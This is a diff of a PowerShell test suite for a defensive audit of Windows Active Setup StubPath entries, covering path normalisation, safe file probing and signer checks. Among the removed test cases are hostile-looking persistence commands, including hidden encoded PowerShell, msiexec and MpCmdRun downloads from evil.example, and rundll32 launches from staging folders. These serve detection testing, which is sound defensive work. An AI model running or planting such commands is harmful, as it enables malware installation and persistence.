-        $shown = $h[0]; if ($shown.Length -gt 110) { $shown = $shown.Substring(0, 110) + '...' }
-        T "hostile: '$shown' is raised" ($v.Sev -eq 'WARNING' -and $v.Line -match "^\[WARNING\] Active Setup 'dz' (StubPath|runs|names) " -and $v.Line -match $h[1]) $v.Line
-    }
-    $crit = @(
-        @('C:\Users\Public\update.exe', "^\[CRITICAL\] Active Setup 'dz' StubPath runs C:\\Users\\Public\\update\.exe from a staging path"),
-        @('rundll32.exe C:\Users\Public\x.dll,Run', 'hands a file in a staging path to rundll32\.exe'),
-        @('powershell.exe -NoProfile -File C:\Users\Public\x.ps1', 'hands a file in a staging path to powershell\.exe'),
-        @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\shell32.dll",Control_RunDLL C:\Users\Public\evil.cpl', 'hands a file in a staging path'),
-        @('pcalua.exe -a C:/Users/Public/evil.exe', 'staging path'),
-        @(('powershell.exe -w hidden -' + 'enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'), 'attack-shaped command content'),
-        @('rundll32.exe url.dll,FileProtocolHandler C:\ProgramData\Acme\evil.exe', 'attack-shaped command content \(fileprotocolhandler\)'),
-        @('rundll32.exe shell32.dll,ShellExec_RunDLL C:\ProgramData\Acme\evil.exe', 'attack-shaped command content'),
-        @('msiexec.exe /q /i https://evil.example/x.msi', 'attack-shaped command content'),
-        @(('"C:\Program Files\Windows Defender\MpCmdRun.exe" -Download' + 'File -url https://evil.example/x -path C:\ProgramData\Acme\dl.exe'), 'attack-shaped command content \(downloadfile\)'),
-        @('cmd.exe /D /C start rundll32.exe url.dll,FileProtocolHandler C:\ProgramData\Acme\evil.exe', 'attack-shaped command content'),
-        # a staging folder under another spelling (1)
-        @('C:\Users\.\Public\tool.exe /s', 'from a staging path'),
-        @('C:\Users\\Public\tool.exe /s', 'from a staging path'),
-        @('C:\Users\x\..\Public\tool.exe /s', 'from a staging path'),
-        @('"C:\Users\.\Public\my tool.exe" /s', 'from a staging path'),
-        @('rundll32.exe C:\Users\.\Public\x.dll,Run', 'hands a file in a staging path to rundll32\.exe'),
-        @('C:\Users\victim\DOWNLO~1\tool.exe', 'StubPath runs C:\\Users\\victim\\Downloads\\tool\.exe from a staging path'),
-        @('regsvr32.exe /s C:\Users\victim\DOWNLO~1\x.dll', 'hands a file in a staging path \(C:\\Users\\victim\\Downloads\\x\.dll\) to regsvr32\.exe'),
-        @('"C:\Program Files\Vendor\app.exe" C:\Users\victim\DOWNLO~1\data.bin', 'hands a file in a staging path \(C:\\Users\\victim\\Downloads\\data\.bin\) to app\.exe'),
-        @('C:\Program Files\..\Users\.\Public\tool.exe /s', 'StubPath runs C:\\Users\\Public\\tool\.exe from a staging path'),
-        @('C:\Program Files\..\Users\.\Public\later.exe /s', 'StubPath runs C:\\Users\\Public\\later\.exe from a staging path .* the file is not there yet'))
-    foreach ($h in $crit) {
-        $v = StubCase $h[0]
-        T "hostile: '$($h[0])' is CRITICAL" ($v.Sev -eq 'CRITICAL' -and $v.Line -match "^\[CRITICAL\] Active Setup 'dz' StubPath " -and $v.Line -match $h[1]) $v.Line
-    }
-    $v = StubCase 'C:\Users\Public\update.exe' '0'
-    T 'an entry switched off (IsInstalled=0) is INFO even when hostile: Windows does not run it' ($v.Sev -eq 'OK' -and $v.Line -match '^\[INFO\] .*IsInstalled=0') $v.Line
-    $v = StubCase 'C:\Users\Public\update.exe' 'String:0'
-    T 'a non-DWORD IsInstalled of 0 is graded as installed (here CRITICAL), never read as switched off' ($v.Sev -eq 'CRITICAL') $v.Line
-    foreach ($k in @('Binary', 'DWord', 'MultiString', 'QWord')) {
-        $v = StubCase '' '1' $k
-        T "a StubPath stored as $k is a WARNING that it is not text, never INFO (10)" ($v.Sev -eq 'WARNING' -and $v.Line -match "^\[WARNING\] Active Setup 'dz' StubPath is not text: the value is stored as $k") $v.Line
-    }
-    $before = $script:opened.Count; $beforeAsked = $script:asked.Count
-    $v = StubCase (('x ' * 15500) + 'y')
-    T 'a 31,000-character StubPath is a WARNING, not parsed: no file is probed and no name looked up' ($v.Sev -eq 'WARNING' -and $v.Line -match 'StubPath is 31001 characters long -- not parsed' -and $script:opened.Count -eq $before -and $script:asked.Count -eq $beforeAsked -and $v.Line.Length -lt 400) $v.Line.Substring(0, [Math]::Min(200, $v.Line.Length))
-    $before = $script:opened.Count
-    $v = StubCase ('C:\ProgramData\gone' + (' w' * 400))
-    T 'a line of 400 words is probed at most as often as CreateProcess tries are read (24)' (($script:opened.Count - $before) -le 24 -and $v.Sev -eq 'WARNING') ("probes: " + ($script:opened.Count - $before))
-
-    # ---- the malign twins of the two argument-only Windows entries ----
-    $script:onPath['u.exe'] = 'C:\Users\me\AppData\Local\Programs\Tool\U.exe'
-    Add-File 'C:\Users\me\AppData\Local\Programs\Tool\U.exe' 'vendor'
-    $v = StubCase 'U'
-    T "a U.exe on the search path shadows the 'U' StubPath -- a WARNING naming it, even validly signed" ($v.Sev -eq 'WARNING' -and $v.Line -match 'would find C:\\Users\\me\\AppData\\Local\\Programs\\Tool\\U\.exe') $v.Line
-    $script:onPath.Remove('u.exe')
-    Add-File 'C:\UserInstall.exe' 'vendor'
-    $v = StubCase '/UserInstall'
-    T "a C:\UserInstall.exe shadows the '/UserInstall' StubPath -- a WARNING naming it" ($v.Sev -eq 'WARNING' -and $v.Line -match 'would find C:\\UserInstall\.exe') $v.Line
-    $script:disk.Remove('c:\userinstall.exe')
-    $v = StubCase '/userinstall'
-    T "only the EXACT text is Windows' own: '/userinstall' is judged like any line (here stale: C:\userinstall.exe is absent and only an administrator can put it there)" ($v.Sev -eq 'OK' -and $v.Line -match '^\[INFO\] .*names C:\\userinstall\.exe, which is not on disk -- a stale entry') $v.Line
-    Add-File 'C:\Program.exe' 'unsigned'
-    $v = StubCase 'C:\Program Files\Vendor\app.exe /x'
-    T 'an unquoted path is run by its FIRST reading that exists: a planted C:\Program.exe is the program, and is raised' ($v.Sev -eq 'WARNING' -and $v.Line -match 'runs C:\\Program\.exe .* not validly signed') $v.Line
-    $script:disk.Remove('c:\program.exe')
+    $g = Get-FileFacts 'C:\Users\Public\odd.exe' $script:baseProbe $dk
+    T "a probe's real path is normalised too" (Test-Same ([string]$g.RealPath) 'C:\Users\Public\odd.exe') ([string]$g.RealPath)
 
     # ---- nothing that is not a plain local file was ever opened or looked up ----
     $bad = @($script:opened | Where-Object {
-        $_ -notmatch '^[CD]:\\' -or $_.Length -gt 259 -or $_.IndexOf(':', 2) -ge 0 -or $_ -match '["<>|*?]' -or
-        @(($_.Substring(3) -split '\\') | Where-Object { $_ -match $script:DeviceNameRx }).Count -gt 0 })
-    T 'no network, mapped, removable, device, stream or over-long path reached the file probe' ($bad.Count -eq 0 -and $script:opened.Count -gt 150) (($bad | Select-Object -First 3) -join ' | ')
-    $badAsk = @($script:asked | Where-Object { $_ -match '[\\/:*?"<>|]' -or $_ -match $script:DeviceNameRx })
-    T 'no name with a drive, a separator, a stream or a device name reached the search-path lookup' ($badAsk.Count -eq 0 -and $script:asked.Count -gt 20) (($badAsk | Select-Object -First 3) -join ' | ')
+        $_ -cnotmatch '^[CD]:\\' -or $_.Length -gt 259 -or $_.Substring(2).Contains(':') -or $_ -cmatch '["<>|*?]' -or
+        @((Get-AsciiFold $_.Substring(3)) -csplit '\\' | Where-Object { $_ -cmatch $script:DeviceNameRx }).Count -gt 0 })
+    T 'no network, mapped, removable, device, stream or over-long path reached the file probe' ($bad.Count -eq 0 -and $script:opened.Count -gt 300) (($bad | Select-Object -First 3) -join ' | ')
+    $badAsk = @($script:asked | Where-Object { $_ -cmatch '[\\/:*?"<>|]' -or (Get-AsciiFold $_) -cmatch $script:DeviceNameRx })
+    T 'no name with a drive, a separator, a stream or a device name reached the search-path lookup' ($badAsk.Count -eq 0 -and $script:asked.Count -gt 40) (($badAsk | Select-Object -First 3) -join ' | ')
     $beforeAsked = $script:asked.Count
     $got = @('Z:evil.exe', 'CON', 'NUL.txt', 'sub\tool.exe', 'x.txt:s', '..\x.exe', 'a/b.exe', 'what?.exe') | ForEach-Object { Find-OnSearchPath $_ $which }
     T 'the search-path lookup itself refuses a name that is not a plain file name, whoever calls it' ((@($got | Where-Object { $_ }).Count -eq 0) -and $script:asked.Count -eq $beforeAsked) ("asked: " + ($script:asked.Count - $beforeAsked))
     $dkAll = { 'Fixed' }
-    foreach ($np in @('C:\Windows\System32\CON', 'C:\Windows\System32\NUL.txt', 'C:\Windows\System32\NUL ', 'C:\Windows\System32\CON .txt', ('C:\x\COM' + [char]0xB9), 'C:\x\LPT1.log', 'C:\x\CONIN$', 'C:\x\CLOCK$', 'C:\x\aux\y.exe',
+    foreach ($np in @('C:\Windows\System32\CON', 'C:\Windows\System32\NUL.txt', 'C:\Windows\System32\NUL ', 'C:\Windows\System32\CON .txt', ('C:\x\COM' + [char]0xB9), 'C:\x\LPT1.log', 'C:\x\CONIN$', 'C:\x\conin$', 'C:\x\CLOCK$', 'C:\x\aux\y.exe',
                       'C:\x\a.txt:s', 'C:evil.exe', 'C:\a*b', 'C:\a?b', 'C:\a|b', '\\h\s\x', '\\?\C:\x', 'x.exe', ('C:\' + ('a' * 260)))) {
-        T "not a path this audit may open: '$(Get-CleanText $np)'" (-not (Test-OpenablePath $np $dkAll)) ''
+        T "not a path this audit may open: '$(Show $np)'" (-not (Test-OpenablePath $np $dkAll)) ''
     }
     T 'a plain file path on a fixed drive may be opened; the same on a network or missing drive may not' ((Test-OpenablePath 'C:\Program Files\Vendor\app.exe' $dk) -and (Test-OpenablePath 'C:\x\console.exe' $dk) -and (Test-OpenablePath 'C:\x\com10.exe' $dk) -and -not (Test-OpenablePath 'Z:\Vendor\app.exe' $dk) -and -not (Test-OpenablePath 'Q:\Vendor\app.exe' $dk)) ''
 
-    # ---- the door, proved from this file's own syntax tree ----
-    # Reading is not a proof that nothing else touches a file. Every command
-    # and .NET type that can must sit inside one of the functions named here.
-    $src = $null; $perr = $null; $tk = $null
-    $ast = [System.Management.Automation.Language.Parser]::ParseFile($PSCommandPath, [ref]$tk, [ref]$perr)
-    $fsCmd = @('Get-Item', 'Get-ChildItem', 'Test-Path', 'Get-AuthenticodeSignature', 'Get-Content', 'Get-Command', 'Resolve-Path', 'Get-FileHash', 'Get-ItemProperty',
-               'Get-ItemPropertyValue', 'Set-Content', 'Add-Content', 'Out-File', 'New-Item', 'Remove-Item', 'Copy-Item', 'Move-Item', 'Start-Process', 'Invoke-Item',
-               'Import-Module', 'Get-Acl', 'Select-String', 'Invoke-Expression', 'Invoke-WebRequest', 'Invoke-RestMethod', 'New-Object', 'Add-Type')
-    $fsType = '^(System\.)?(IO\.(File|Directory|FileInfo|DirectoryInfo|DriveInfo|FileStream|StreamReader|Path)|Diagnostics\.(FileVersionInfo|Process)|Net\.\w+)$|^DozeSec\.|^Microsoft\.Win32\.Registry'
-    $door = @('Read-ImageFacts', 'Get-LongPath', 'Get-ReparseTag', 'Test-AbsentForSure', 'Get-WhenLine', 'Get-RegKeyLastWrite', 'Read-RegValueState', 'Read-ActiveSetupRoot', 'Write-Marker', 'Get-DriveKind')
-    function OwnerOf { param($Node)
-        $p = $Node.Parent
-        while ($null -ne $p) { if ($p -is [System.Management.Automation.Language.FunctionDefinitionAst]) { return $p.Name }; $p = $p.Parent }
-        return '(top level)'
-    }
-    $viol = New-Object System.Collections.Generic.List[string]
-    $nDoor = 0
-    foreach ($c in $ast.FindAll({ param($n) $n -is [System.Management.Automation.Language.CommandAst] }, $true)) {
-        $name = $c.GetCommandName()
-        if ($name -and $fsCmd -contains $name) {
-            $o = OwnerOf $c
-            # New-Object of a list or a string builder is not a file.
-            if ($name -eq 'New-Object' -and $c.Extent.Text -match 'System\.Collections\.|System\.Text\.StringBuilder') { continue }
-            if ($door -contains $o) { $nDoor++ } else { $viol.Add("$name in $o (line $($c.Extent.StartLineNumber))") }
-        }
-    }
-    foreach ($e in $ast.FindAll({ param($n) $n -is [System.Management.Automation.Language.TypeExpressionAst] }, $true)) {
-        if ($e.TypeName.FullName -match $fsType) {
-            $o = OwnerOf $e
-            if ($door -contains $o) { $nDoor++ } else { $viol.Add("[$($e.TypeName.FullName)] in $o (line $($e.Extent.StartLineNumber))") }
-        }
-    }
-    T 'every command and type that can touch a file, the registry or the network sits inside a door function (read from this file''s own syntax tree)' ($viol.Count -eq 0 -and $nDoor -ge 15 -and @($perr).Count -eq 0) (($viol | Select-Object -First 6) -join ' | ')
-    $calls = @($ast.FindAll({ param($n) $n -is [System.Management.Automation.Language.CommandAst] -and $n.InvocationOperator -eq 'Ampersand' -and
-                              $n.CommandElements[0] -is [System.Management.Automation.Language.VariableExpressionAst] }, $true))
-    $probeCalls = @($calls | Where-Object { $_.CommandElements[0].VariablePath.UserPath -ieq 'Probe' } | ForEach-Object { OwnerOf $_ })
-    $whichCalls = @($calls | Where-Object { $_.CommandElements[0].VariablePath.UserPath -ieq 'Which' } | ForEach-Object { OwnerOf $_ })
-    T 'the file probe is called from Get-FileFacts and nowhere else; the search-path lookup from Find-OnSearchPath and nowhere else' ($probeCalls.Count -eq 1 -and $probeCalls[0] -eq 'Get-FileFacts' -and $whichCalls.Count -eq 1 -and $whichCalls[0] -eq 'Find-OnSearchPath') (("probe: " + ($probeCalls -join ',')) + ' which: ' + ($whichCalls -join ','))
+    # ---- the walk down a path: links first, only "not found" is absent ----
+    # A pretend tree: name -> attributes (0x10 folder, 0x400 link or
+    # placeholder), tags, listings; every call is recorded in order.
+    $script:calls = New-Object System.Collections.Generic.List[string]
+    $tree = @{ 'c:\a' = 0x10; 'c:\a\b' = 0x10; 'c:\a\b\f.exe' = 0x20; 'c:\a\link' = 0x410; 'c:\a\cloud' = 0x410; 'c:\a\wof.exe' = 0x420; 'c:\a\file.txt' = 0x20; 'c:\a\nolist' = 0x10; 'c:\a\sp' = 0x10 }
+    $tags = @{ 'c:\a\link' = [uint32]2684354563; 'c:\a\wof.exe' = [uint32]2147483671 }
+    $lists = @{ 'c:\a\' = @('b', 'link', 'cloud', 'wof.exe', 'file.txt', 'denied', 'nolist', 'sp', 'gone.exe ', 'dots..', 'dotz', ([string][char]0xC9 + 't ')); 'c:\a\sp\' = @('x') }
+    $attr = { param([string]$p) [void]$script:calls.Add('attr ' + $p); $k = Get-AsciiFold $p
+        if ($k -ceq 'c:\a\denied') { return @{ Ok = $false; Denied = $true; Why = 'Access is denied.' } }
+        if ($k -ceq 'c:\a\notready') { return @{ Ok = $false; Why = 'The device is not ready.' } }
+        if ($tree.ContainsKey($k)) { return @{ Ok = $true; Value = $tree[$k] } }
+        return @{ Missing = $true } }
+    $tag = { param([string]$p) [void]$script:calls.Add('tag ' + $p); $k = Get-AsciiFold $p; if ($tags.ContainsKey($k)) { return $tags[$k] }; return $null }
+    $list = { param([string]$p) [void]$script:calls.Add('list ' + $p); $k = Get-AsciiFold $p
+        if ($k -ceq 'c:\a\nolist\') { return @{ Ok = $false; Denied = $true; Why = 'Access is denied.' } }
+        if ($lists.ContainsKey($k)) { return @{ Ok = $true; Names = $lists[$k] } }
+        return @{ Missing = $true } }
+    function WalkCase { param([string]$P) $script:calls.Clear(); return (Get-PathWalk $P $attr $tag $list) }
+    $w = WalkCase 'C:\a\b\f.exe'
+    T 'walk: an ordinary file is cleared to be opened, after every folder on the way was looked at' ($w.State -eq 'go' -and ($script:calls -join '|') -ceq 'attr C:\a|attr C:\a\b|attr C:\a\b\f.exe') ($script:calls -join '|')
+    $w = WalkCase 'C:\a\link\x\y.exe'
+    T 'walk: a link on the way is not followed -- nothing below it is touched' ($w.State -eq 'reparse' -and (Test-Same ([string]$w.Link) 'C:\a\link') -and @($script:calls | Where-Object { $_ -cmatch 'link\\' }).Count -eq 0) ($script:calls -join '|')
+    $w = WalkCase 'C:\a\cloud\y.exe'
+    T 'walk: a reparse point whose tag could not be read counts as a link (a cloud placeholder would be fetched)' ($w.State -eq 'reparse') ([string]$w.State)
+    $w = WalkCase 'C:\a\wof.exe'
+    T 'walk: a file Windows itself keeps compressed (WOF tag) is an ordinary file' ($w.State -eq 'go') ([string]$w.State)
+    $w = WalkCase 'C:\a\denied\y.exe'
+    T 'walk: a folder whose attributes could not be read is UNREAD, and nothing below it is touched (a failed read is not the end of the walk)' ($w.State -eq 'unread' -and @($script:calls | Where-Object { $_ -cmatch 'denied\\' }).Count -eq 0) (([string]$w.State) + ' | ' + ($script:calls -join '|'))
+    $w2 = WalkCase 'C:\a\notready\y.exe'
+    T 'walk: "access denied" is told apart from every other failure (a standard-user token can explain only the first)' ($w.Denied -eq $true -and $w2.State -eq 'unread' -and $w2.Denied -eq $false) ("denied: $($w.Denied) | not ready: $($w2.State) $($w2.Denied)")
+    $w = WalkCase 'C:\a\nothere\y.exe'
+    T 'walk: a folder on the way that is not there makes the path absent' ($w.State -eq 'absent') ([string]$w.State)
+    $w = WalkCase 'C:\a\b\nothere.exe'
+    T 'walk: the file itself not being there is left to the caller, who asks its folder' ($w.State -eq 'go') ([string]$w.State)
+    $w = WalkCase 'C:\a\file.txt\y.exe'
+    T 'walk: a file where a folder is needed makes the path absent' ($w.State -eq 'absent') ([string]$w.State)
+    $w = WalkCase 'C:\a\link\gone.exe \x.exe'
+    T 'walk: a folder name ending in a space UNDER A LINK is never listed -- the link is met first' ($w.State -eq 'reparse' -and @($script:calls | Where-Object { $_ -cmatch '^list ' }).Count -eq 0) ($script:calls -join '|')
+    $w = WalkCase 'C:\a\gone.exe \x.exe'
+    T 'walk: a folder name ending in a space that its parent LISTS is unread (never opened), found by exact name' ($w.State -eq 'unread' -and ($script:calls -join '|') -ceq 'attr C:\a|list C:\a\') (([string]$w.State) + ' | ' + ($script:calls -join '|'))
+    $w = WalkCase 'C:\a\other.exe \x.exe'
+    T 'walk: a folder name ending in a space that its parent does NOT list is absent' ($w.State -eq 'absent') ([string]$w.State)
+    $w = WalkCase 'C:\a\dots..\x.exe'
+    T 'walk: a folder name ending in periods that the parent holds is unread' ($w.State -eq 'unread') ([string]$w.State)
+    $w = WalkCase 'C:\a\dotz..\x.exe'
+    T 'walk: a folder name ending in periods is unread when the parent holds the name WITHOUT them (Windows may read it either way)' ($w.State -eq 'unread') ([string]$w.State)
+    $w = WalkCase 'C:\a\GONE.EXE \x.exe'
+    T 'walk: the name is looked for the way the disk compares names -- without case' ($w.State -eq 'unread') ([string]$w.State)
+    $w = WalkCase ('C:\a\' + [char]0xE9 + 't \x.exe')
+    T 'walk: ... for every letter, not only A-Z (the cautious answer is "it is there")' ($w.State -eq 'unread') ([string]$w.State)
+    $w = WalkCase 'C:\a\nolist\sp \x.exe'
+    T 'walk: when the folder that would hold it cannot be listed, the answer is unread, never absent (and a refusal is said as one)' ($w.State -eq 'unread' -and $w.Denied -eq $true) (([string]$w.State) + ' ' + [string]$w.Denied)
 
     # ---- pieces ----
     $np = @(
         @('C:\Users\.\Public\x.exe', 'C:\Users\Public\x.exe'), @('C:\Users\\Public\x.exe', 'C:\Users\Public\x.exe'), @('C:/Users/Public/x.exe', 'C:\Users\Public\x.exe'),
         @('C:\Users\x\..\Public\x.exe', 'C:\Users\Public\x.exe'), @('C:\..\..\x.exe', 'C:\x.exe'), @('C:\Windows\Tasks.\x.exe', 'C:\Windows\Tasks\x.exe'),
-        @('C:\a\x.exe. .', 'C:\a\x.exe'), @('C:\a \x.exe', 'C:\a \x.exe'), @('C:\a\...\x.exe', 'C:\a\...\x.exe'), @('\\h\s\x', '\\h\s\x'))
-    foreach ($q in $np) { T "Windows reads '$($q[0])' as '$($q[1])'" ((Get-NormalWinPath $q[0]) -ceq $q[1]) (Get-NormalWinPath $q[0]) }
-    T 'a staging folder is found under another spelling, and a folder that only begins like one is not one' ((Test-StagingText 'C:\Users\.\Public\x.exe /s') -and (Test-StagingText 'xcopy C:\src C:\Users\Public') -and (Test-StagingText '"C:\Users\Public"') -and
-        -not (Test-StagingText 'C:\Users\Public Documents\x.exe') -and -not (Test-StagingText 'C:\Temp Files\x.exe /s') -and -not (Test-StagingText '"C:\Program Files\Vendor\Downloads Manager\dm.exe" /s')) ''
-    T 'a forward slash is a separator in a CreateProcess try, and .exe is added only when the last name has no extension' ((Get-TryPath 'C:/Program Files/Acme.v2/evil') -eq 'C:\Program Files\Acme.v2\evil.exe' -and (Get-TryPath 'C:\a\gone.exe /s') -eq 'C:\a\gone.exe \s.exe' -and (Get-TryPath 'C:\a\tool.') -eq 'C:\a\tool.' -and (Get-TryPath 'C:\a\x.dat') -eq 'C:\a\x.dat') (Get-TryPath 'C:\a\gone.exe /s')
+        @('C:\a\x.exe. .', 'C:\a\x.exe'), @('C:\a \x.exe', 'C:\a \x.exe'), @('C:\a\...\x.exe', 'C:\a\...\x.exe'), @('\\h\s\x', '\\h\s\x'),
+        @(('C:\Windows\' + $SHY + '\System32\x.exe'), ('C:\Windows\' + $SHY + '\System32\x.exe')), @(('C:\a\.' + $ZW + '\x.exe'), ('C:\a\.' + $ZW + '\x.exe')))
+    foreach ($q in $np) { T "Windows reads '$(Show $q[0])' as '$(Show $q[1])'" (Test-Same (Get-NormalWinPath $q[0]) $q[1]) (Show (Get-NormalWinPath $q[0])) }
+    T 'a staging folder is found under another spelling, with or without a drive letter; a folder that only begins like one is not one' ((Test-StagingText 'C:\Users\.\Public\x.exe /s') -and (Test-StagingText 'xcopy C:\src C:\Users\Public') -and (Test-StagingText '"C:\Users\Public"') -and (Test-StagingText '/load \Users\.\Public\x') -and (Test-StagingText '..\..\Users\Public\x') -and (Test-StagingText 'C:\USERS\PUBLIC\x') -and
+        -not (Test-StagingText 'C:\Users\Public Documents\x.exe') -and -not (Test-StagingText 'C:\Temp Files\x.exe /s') -and -not (Test-StagingText '"C:\Program Files\Vendor\Downloads Manager\dm.exe" /s') -and -not (Test-StagingText 'C:\Users\v\AppData\Local\Temp\..\x.exe') -and
+        -not (Test-StagingText ('C:\Users\Publ' + [char]0x0131 + 'c\x.exe')) -and -not (Test-StagingText '/l*v C:\Users\Public\a.log' 'C:\Users\Public\a.log')) ''
+    T 'a forward slash is a separator in a CreateProcess try, and .exe is added only when the last name has no extension' ((Test-Same (Get-TryPath 'C:/Program Files/Acme.v2/evil') 'C:\Program Files\Acme.v2\evil.exe') -and (Test-Same (Get-TryPath 'C:\a\gone.exe /s') 'C:\a\gone.exe \s.exe') -and (Test-Same (Get-TryPath 'C:\a\tool.') 'C:\a\tool.') -and (Test-Same (Get-TryPath 'C:\a\x.dat') 'C:\a\x.dat')) (Get-TryPath 'C:\a\gone.exe /s')
+    T 'a reading that ends in a backslash names a folder, not a program: it is not a try' (@(Get-CreateProcessTries 'C:\a\ b.exe').Count -eq 1 -and (Test-Same ([string]@(Get-CreateProcessTries 'C:\a\ b.exe')[0].Try) 'C:\a\ b.exe')) ((@(Get-CreateProcessTries 'C:\a\ b.exe') | ForEach-Object { $_.Try }) -join ' | ')
+    T 'CreateProcess splits on a space or a tab only: a no-break space, or a soft hyphen after a backslash, is part of the name' ((@(Get-CreateProcessTries ('C:\a\app' + $NBSP)).Count -eq 1) -and (Test-Same ([string]@(Get-CreateProcessTries ('C:\a\app' + $NBSP))[0].Try) ('C:\a\app' + $NBSP + '.exe')) -and (@(Get-CreateProcessTries ('C:\a\' + $SHY + ' /x')).Count -eq 2)) ((@(Get-CreateProcessTries ('C:\a\' + $SHY + ' /x')) | ForEach-Object { Show $_.Try }) -join ' | ')
+    T 'a folder name loses its trailing space in the second reading; the file name and the rest are kept' ((Test-Same (Get-SpaceTrimmedPath 'C:\a \b  \c d.exe') 'C:\a\b\c d.exe') -and (Test-Same (Get-SpaceTrimmedPath 'C:\a\b.exe') 'C:\a\b.exe') -and (Test-Same (Get-SpaceTrimmedPath 'C:\a\ \b.exe') 'C:\a\b.exe')) (Get-SpaceTrimmedPath 'C:\a \b  \c d.exe')
     T 'a name no file can have is told from one that may exist but may not be opened' ((Test-ImpossibleName 'C:\a\gone.exe C:\b\c.xml') -and (Test-ImpossibleName 'C:\a\gone.exe "x') -and (Test-ImpossibleName ('C:\' + ('a' * 260))) -and -not (Test-ImpossibleName 'C:\a\gone.exe a:b.exe') -and -not (Test-ImpossibleName 'C:\a\NUL.exe')) ''
     $d = Get-DllSpec '"C:\Program Files\Vendor\x y.dll",Entry'
-    T 'a quoted DLL path with spaces is read whole' ($d.Ok -and $d.Dll -eq 'C:\Program Files\Vendor\x y.dll' -and $d.Export -eq 'Entry' -and -not $d.Tail) ($d.Dll + ' | ' + $d.Export)
+    T 'a quoted DLL path with spaces is read whole' ($d.Ok -and (Test-Same $d.Dll 'C:\Program Files\Vendor\x y.dll') -and (Test-Same $d.Export 'Entry') -and $d.Tail.Length -eq 0) ($d.Dll + ' | ' + $d.Export)
     $d = Get-DllSpec 'shell32.dll,Control_RunDLL desk.cpl,,2'
-    T 'what follows the entry point is kept apart as the text handed to it' ($d.Ok -and $d.Dll -eq 'shell32.dll' -and $d.Export -eq 'Control_RunDLL' -and $d.Tail -eq 'desk.cpl,,2') ($d.Dll + ' | ' + $d.Export + ' | ' + $d.Tail)
+    T 'what follows the entry point is kept apart as the text handed to it' ($d.Ok -and (Test-Same $d.Dll 'shell32.dll') -and (Test-Same $d.Export 'Control_RunDLL') -and (Test-Same $d.Tail 'desk.cpl,,2')) ($d.Dll + ' | ' + $d.Export + ' | ' + $d.Tail)
     T 'an unquoted DLL name ends at the first space, as rundll32 reads it: one with a space in it is not accounted for' (-not (Get-DllSpec 'C:\Program Files\Vendor\x.dll,Entry').Ok -and -not (Get-DllSpec 'shell32.dll Control_RunDLL').Ok -and -not (Get-DllSpec 'shell32.dll,#61').Ok -and -not (Get-DllSpec '').Ok) ''
-    $a = Get-StockArgAccount -Kind 'stock-inert' -Rest ' /s /n /i:/UserInstall --channel=stable OCInstallUserConfigOE -UserConfig /FirstLogon'
-    T 'plain switches and plain words are accounted for; nothing is left to verify' ($a.Ok -and @($a.Files).Count -eq 0) $a.Why
-    T 'the Windows folder is admin-only by name, its user-writable folders are not, and neither is ProgramData or another drive' ((Test-AdminOnlyPath 'C:\Windows\System32\x.dll' $SR) -and (Test-AdminOnlyPath 'C:\Program Files (x86)\V\x.exe' $SR) -and (Test-AdminOnlyPath 'C:\Program.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\Windows\Tasks\x.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\Windows\Tasks.\x.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\ProgramData\x.exe' $SR) -and -not (Test-AdminOnlyPath 'D:\Program Files\V\x.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\NewFolder\x.exe' $SR)) ''
-    T 'text from the registry is printed on one line, without control or text-direction characters' ((Get-CleanText ("a`r`nb" + [char]0x202E + "c`td" + [char]0x2028 + 'e')) -eq 'a b c d e') (Get-CleanText ("a`r`nb" + [char]0x202E + 'c'))
+    T 'plain switches and plain words are accounted for; a path, a number, an address and a quoted string are not' ((Get-UnaccountedArg ' /s /n /i:/UserInstall --channel=stable OCInstallUserConfigOE -UserConfig /FirstLogon').Length -eq 0 -and (Test-Same (Get-UnaccountedArg ' /s 3389') '3389') -and (Test-Same (Get-UnaccountedArg ' -x a.b') 'a.b') -and (Test-Same (Get-UnaccountedArg ' "x"') 'x') -and (Test-Same (Get-UnaccountedArg (' -User' + $K)) ('-User' + $K))) (Get-UnaccountedArg ' /s 3389')
+    T 'the Windows folder is admin-only by name, its user-writable folders are not, and neither is ProgramData, another drive or a look-alike of Program Files' ((Test-AdminOnlyPath 'C:\Windows\System32\x.dll' $SR) -and (Test-AdminOnlyPath 'C:\WINDOWS\system32\x.dll' $SR) -and (Test-AdminOnlyPath 'C:\Program Files (x86)\V\x.exe' $SR) -and (Test-AdminOnlyPath 'C:\Program.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\Windows\Tasks\x.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\Windows\TRACING\x.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\Windows\Tasks.\x.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\ProgramData\x.exe' $SR) -and -not (Test-AdminOnlyPath 'D:\Program Files\V\x.exe' $SR) -and -not (Test-AdminOnlyPath 'C:\NewFolder\x.exe' $SR) -and
+        -not (Test-AdminOnlyPath ('C:\Program F' + $DOTI + 'les\V\x.exe') $SR) -and -not (Test-AdminOnlyPath ('C:\W' + $DOTI + 'ndows\System32\x.dll') $SR) -and -not (Test-AdminOnlyPath ('C:\Program' + $SHY + ' Files\V\x.exe') $SR)) ''
+    T 'only the whole name of a Microsoft signer counts; a name that begins with Microsoft does not' ((Test-MicrosoftSigner 'Microsoft Windows') -and (Test-MicrosoftSigner 'Microsoft Corporation') -and -not (Test-MicrosoftSigner 'Microsoft Windows Hardware Compatibility Publisher') -and -not (Test-MicrosoftSigner 'Microsoft Solutions LLC') -and -not (Test-MicrosoftSigner 'microsoft windows') -and -not (Test-MicrosoftSigner ('Microsoft Windows' + $ZW))) ''
+    T "text is printed on one line, and a character outside plain ASCII by its number, so a look-alike letter cannot pass for the letter" ((Test-Same (Get-CleanText ("a`r`nb" + [char]0x202E + "c`td" + [char]0x2028 + 'e' + $K + $SHY)) 'a  b<U+202E>c d e<U+212A><U+00AD>')) (Get-CleanText ("a`r`nb" + [char]0x202E + 'c'))
